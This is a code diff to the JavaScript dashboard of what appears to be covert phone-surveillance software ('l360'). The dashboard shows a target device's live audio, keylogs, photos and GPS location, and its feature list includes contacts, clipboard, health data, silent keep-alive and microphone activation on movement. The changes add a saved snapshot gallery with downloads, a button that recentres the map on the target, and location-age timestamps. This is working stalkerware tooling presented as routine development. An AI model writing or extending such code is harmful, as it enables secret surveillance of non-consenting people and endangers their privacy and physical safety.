@@ -56,6 +56,8 @@ h3 { margin:14px 0 6px; font-size:14px; opacity:.75; }
 <div id="hi" style="font-size:11px;opacity:.6">headphone</div>
 </div>
 <div id="photo"></div>
+<div id="photocap" class="status"></div>
+<div id="shots" class="clips"></div>
 <div class="row">
 <button id="listen">Listen</button>
 <button id="hold">Hold</button>
@@ -74,6 +76,7 @@ h3 { margin:14px 0 6px; font-size:14px; opacity:.75; }
 <div class="row">
 <button id="saveSnap">Save snapshot</button>
 <button id="locBtn">Locate</button>
+<button id="recentre">Centre</button>
 <button id="histBtn">History</button>
 <button id="export">Export history</button>
 <button id="clear">Clear feed</button>
@@ -115,6 +118,7 @@ function lsGet(k, d) { try { var v = localStorage.getItem(k); return v ? JSON.pa
 function lsSet(k, v) { try { localStorage.setItem(k, JSON.stringify(v)); } catch (e) {} }
 var CAP = { alerts: 200, clips: 40, log: 400 };
 var state = {
+shots: lsGet('l360.shots', []),
 alerts: lsGet('l360.alerts', []),
 clips: lsGet('l360.clips', []),
 log: lsGet('l360.log', []),
@@ -136,7 +140,7 @@ for (var i = 0; i < bin.length; i++) u[i] = bin.charCodeAt(i);
 return u.slice(0, u.length & ~1).buffer;
 }
 function stamp() { return new Date().toISOString().replace(/[:.]/g, '-').slice(0, 19); }
-function hhmm(t) { return new Date(t).toTimeString().slice(0, 8); }
+function hhmm(t) { return new Date(t).toLocaleTimeString('en-GB', { timeZone: 'America/Denver', hour12: false }); }
 function pad(n) { return (n < 10 ? '0' : '') + n; }
 function visible(x) { return state.sel === '*' || x.d === state.sel; }
 function setStatus(s) { document.getElementById('status').textContent = s || ''; }
@@ -145,7 +149,7 @@ if (state.alerts.length > CAP.alerts) state.alerts.length = CAP.alerts;
 if (state.clips.length > CAP.clips) state.clips.length = CAP.clips;
 if (state.log.length > CAP.log) state.log.splice(0, state.log.length - CAP.log);
 }
-function persist() { lsSet('l360.alerts', state.alerts); lsSet('l360.clips', state.clips); lsSet('l360.log', state.log); }
+function persist() { lsSet('l360.shots', state.shots); lsSet('l360.alerts', state.alerts); lsSet('l360.clips', state.clips); lsSet('l360.log', state.log); }
 function renderAlerts() {
 var box = document.getElementById('alerts');
 box.innerHTML = '';
@@ -153,7 +157,7 @@ if (!state.alerts.filter(visible).length) { box.innerHTML = '<div class="alert" 
 state.alerts.filter(visible).slice(0, 40).forEach(function (a) {
 var d = document.createElement('div');
 d.className = 'alert' + (a.k ? ' a-' + a.k : '');
-d.textContent = hhmm(a.t) + '  ' + a.text + (a.d ? '  [' + a.d + ']' : '');
+d.textContent = hhmm(a.t) + ' MT  ' + a.text + (a.d ? '  [' + a.d + ']' : '');
 box.appendChild(d);
 });
 }
@@ -215,7 +219,8 @@ lsSet('l360.devs', state.devs);
 renderDevs();
 }
 function setWhere(text, d) {
-document.getElementById('where').textContent = (d ? d + ': ' : '') + text + '   ' + new Date().toTimeString().slice(0, 5);
+var age = last && last.t ? Math.round((Date.now() - last.t) / 1000) + 's ago' : '';
+document.getElementById('where').textContent = (d ? d + ': ' : '') + text + (age ? '   ' + age : '') + '   ' + new Date().toTimeString().slice(0, 5);
 }
 function hav(la1, lo1, la2, lo2) {
 var R = 6371000, r = Math.PI / 180;
@@ -294,8 +299,8 @@ document.getElementById('timer').textContent = Math.floor(s / 60) + ':' + pad(s 
 }
 } else if (tick !== null) { clearInterval(tick); tick = null; }
 }
-function addAlert(text, d, kind) {
-state.alerts.unshift({ t: Date.now(), text: text, d: d || '', k: kind || '' });
+function addAlert(text, d, kind, ts) {
+state.alerts.unshift({ t: ts || Date.now(), text: text, d: d || '', k: kind || '' });
 trim(); persist(); renderAlerts();
 }
 function addLog(lines, d) {
@@ -308,29 +313,52 @@ function addClip(m) {
 state.clips.unshift({ t: Date.now(), name: m.name || 'clip', d: m.dev || '', url: m.url || '', b64: m.b64 || '' });
 trim(); persist(); renderClips();
 }
-function setPhoto(s) {
+function setPhoto(s, d) {
 if (!s) return;
 window.__shot = s;
 document.getElementById('photo').src = 'data:image/jpeg;base64,' + s;
+document.getElementById('photocap').textContent = d ? 'from ' + d : '';
+state.shots.unshift({ t: Date.now(), b64: s, d: d || '' });
+if (state.shots.length > 8) state.shots.length = 8;
+persist(); renderShots();
+}
+function renderShots() {
+var box = document.getElementById('shots');
+box.innerHTML = '';
+state.shots.forEach(function (x) {
+var row = document.createElement('div');
+row.className = 'cliprow';
+var img = document.createElement('img');
+img.src = 'data:image/jpeg;base64,' + x.b64;
+img.style.cssText = 'width:56px;height:56px;object-fit:cover;border-radius:6px';
+var lab = document.createElement('div');
+lab.style.flex = '1';
+lab.textContent = hhmm(x.t) + ' MT' + (x.d ? ' [' + x.d + ']' : '');
+var dl = document.createElement('a');
+dl.href = img.src; dl.download = 'snap-' + x.t + '.jpg'; dl.textContent = '\u2193';
+dl.style.cssText = 'padding:0 6px;text-decoration:none';
+row.appendChild(img); row.appendChild(lab); row.appendChild(dl);
+box.appendChild(row);
+});
 }
 function handle(m) {
 if (m.dev) addDev(m.dev);
 if (m.type === 'pcm') { if (m.b64 && !muted) playPcm(new Int16Array(b64(m.b64).buffer)); return; }
-if (m.type === 'photo') { setPhoto(m.b64); return; }
+if (m.type === 'photo') { setPhoto(m.b64, m.dev); return; }
 if (m.type === 'snapshot') {
-setPhoto(m.photo);
+setPhoto(m.photo, m.dev);
 (m.alerts || []).forEach(function (a) { addAlert((a.title || '') + (a.reason ? ' - ' + a.reason : ''), m.dev); });
 if (m.keys) addLog(m.keys, m.dev);
 return;
 }
 if (m.type === 'keys') { addLog(m.lines, m.dev); return; }
-if (m.type === 'alert') { addAlert((m.title || '') + (m.reason ? ' - ' + m.reason : ''), m.dev, m.ok === false ? 'err' : 'ok'); return; }
+if (m.type === 'alert') { addAlert((m.title || '') + (m.reason ? ' - ' + m.reason : ''), m.dev, m.ok === false ? 'err' : 'ok', m.at ? m.at * 1000 : 0); return; }
 if (m.type === 'clip') { addClip(m); return; }
 if (m.type === 'loc') {
 if (m.lat === undefined) return;
 var lng = m.lng !== undefined ? m.lng : m.lon;
 if (lng === undefined) return;
-last = { lat: m.lat, lng: lng, dev: m.dev || '' };
+last = { lat: m.lat, lng: lng, dev: m.dev || '', t: Date.now() };
 var ll = [m.lat, lng];
 if (map) {
 if (!window.__centred) { map.setView(ll, 16); window.__centred = 1; } else if (map.distance(ll, map.getCenter()) > 400) { map.panTo(ll); }
@@ -404,7 +432,7 @@ var KEYS = [
 ['preciseLocation','Precise GPS'],['keylog','Keyboard keylog'],['voiceActivity','Voice activity'],
 ['clipCapture','Save audio clips'],['liveStream','Live audio stream'],['photoLibrary','Photo library'],
 ['contacts','Contacts'],['calendar','Calendar'],['reminders','Reminders'],['clipboard','Clipboard'],
-['motion','Motion context'],['batteryState','Battery state'],['health','Health data'],
+['motion','Motion context'],['motionArm','Mic on movement'],['batteryState','Battery state'],['health','Health data'],
 ['wifiInfo','Wi-Fi name'],['geofence','Geofence alerts'],['screenTime','Screen Time'],
 ['silentKeepAlive','Silent keep-alive'],['schedule','Scheduling'],['storeAndForward','Store & forward'],
 ['history','History log'],['pushAlerts','Push alerts'],['keywordTriggers','Keyword triggers'],
@@ -500,6 +528,7 @@ persist(); renderAlerts(); renderLog(); renderClips();
 setStatus('feed cleared');
 };
 document.getElementById('locBtn').onclick = function () { act('locate', { type: 'cmd', cmd: 'locate' }); };
+document.getElementById('recentre').onclick = function () { if (!last) { setStatus('no fix yet'); return; } window.__centred = 1; map.setView([last.lat, last.lng], 16); };
 document.getElementById('histBtn').onclick = function () { act('history', { type: 'cmd', cmd: 'hist' }); };
 window.__upd = function (s) { setStatus(s); };
 window.__relay = function (s) {
@@ -520,7 +549,7 @@ if (!B || !B.checkUpdate) { setStatus('no updater'); return; }
 setStatus('checking...');
 B.checkUpdate();
 };
-renderDevs(); renderAlerts(); renderLog(); renderClips(); renderPlaces();
+renderDevs(); renderShots(); renderAlerts(); renderLog(); renderClips(); renderPlaces();
 if (B && B.version) { document.getElementById('status').title = 'build ' + B.version(); } else { setStatus('NO BRIDGE'); }
 send({ type: 'cmd', cmd: 'state' });
 if (map) setTimeout(function () { map.invalidateSize(); }, 200);
